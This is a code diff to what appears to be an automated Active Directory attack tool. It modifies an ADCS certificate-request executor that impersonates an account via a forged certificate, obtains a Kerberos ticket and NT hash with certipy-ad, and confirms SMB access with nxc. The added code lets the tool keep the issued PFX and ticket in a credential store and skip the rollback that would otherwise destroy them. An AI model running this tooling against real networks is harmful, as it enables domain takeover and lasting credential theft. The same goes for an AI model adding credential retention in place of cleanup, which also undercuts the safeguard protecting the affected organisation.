@@ -18,13 +18,14 @@ from __future__ import annotations
 from dataclasses import replace
 from pathlib import Path
 
-from .. import netresolve, proof
+from .. import netresolve, proof, states
+from ..credential_store import CredentialStore
 from ..recommend import values
 from .adcs_esc1 import (ADCSESC1Executor, _RE_REQ_ISSUED, _RE_AUTH_OK,
                         _RE_NXC_PWNED, _RE_NXC_AUTH_OK)
 from ._reveal_common import pkinit_hashes
 from ._rollback_common import key_material_obligation
-from .base import StepRecord, redact_argv
+from .base import CAP_CCACHE, CAP_PFX, Credential, StepRecord, redact_argv
 
 
 class ADCSRequestExecutor(ADCSESC1Executor):
@@ -33,6 +34,12 @@ class ADCSRequestExecutor(ADCSESC1Executor):
     verified_recipe = False
     template_default = ""
     template_description = ""
+
+    def produced(self, ctx, finding, params, artifact):
+        recovered = super().produced(ctx, finding, params, artifact)
+        if artifact.get("complete"):
+            recovered.extend(artifact.get("_retained_credentials", ()))
+        return recovered
 
     def _auth_binding_ok(self, output, cfg, v):
         """Allow a recipe to demand evidence of the certificate's mapped identity."""
@@ -86,8 +93,32 @@ class ADCSRequestExecutor(ADCSESC1Executor):
         return requests + [
             f"certipy-ad auth -pfx *** -dc-ip {ctx.config.dc_ip} (PKINIT -> TGT + NT hash)",
             f"nxc smb {v['target_host']} --use-kcache (ticket-backed access = proof)",
-            "ROLLBACK: destroy all issued .pfx / .ccache key material; verify file absence",
+            ("RETAIN: save issued PFX and ticket in the private credential store"
+             if ctx.config.retain_access and self.retention_supported else
+             "ROLLBACK: destroy all issued .pfx / .ccache key material; verify file absence"),
         ]
+
+    def _retained_credentials(self, ctx, principal, pfx, ccache):
+        """Save both bearer forms before declaring a retained path complete."""
+        if not pfx or not ccache:
+            raise ValueError("missing bearer material")
+        for path in (pfx, ccache):
+            material = Path(path)
+            if not material.is_file() or not material.stat().st_size:
+                raise ValueError("missing bearer material")
+            material.chmod(0o600)
+        account = self._upn(principal, ctx.config.domain)
+        credentials = [
+            Credential(state=states.cred_for(account), channel=channel,
+                       value=str(path), principal=account,
+                       domain=ctx.config.domain, secret_type=kind,
+                       source_technique=self.technique,
+                       auth_usable=(kind == "ccache"))
+            for kind, channel, path in (("pfx", CAP_PFX, pfx),
+                                        ("ccache", CAP_CCACHE, ccache))
+        ]
+        CredentialStore.from_config(ctx.config).upsert(credentials)
+        return credentials
 
     def execute(self, ctx, finding, params):
         artifact = {"_reveal": []}
@@ -189,6 +220,15 @@ class ADCSRequestExecutor(ADCSESC1Executor):
             proof_token=proof.proof_token(self.technique, cfg.domain, v["ca"],
                                           v["template"], v["impersonate"], "cert_pkinit"),
             extra={"ca": v["ca"], "template": v["template"], "ca_host": v["ca_host"]})
+        if cfg.retain_access and self.retention_supported and auth_ok and access_ok:
+            try:
+                artifact["_retained_credentials"] = self._retained_credentials(
+                    ctx, v["impersonate"], pfx, ccache)
+            except (OSError, ValueError, TypeError):
+                errors.append("retention_persistence_failed")
+            else:
+                mutation["retained"] = True
+                return finish(terminal, True)
         self._rollback(ctx, v["ca"], serial, mutation, steps, errors, pfx, ccache)
         errors.append(f"advisory:rotate_credentials:{self._upn(v['impersonate'], cfg.domain)}")
         if serial:
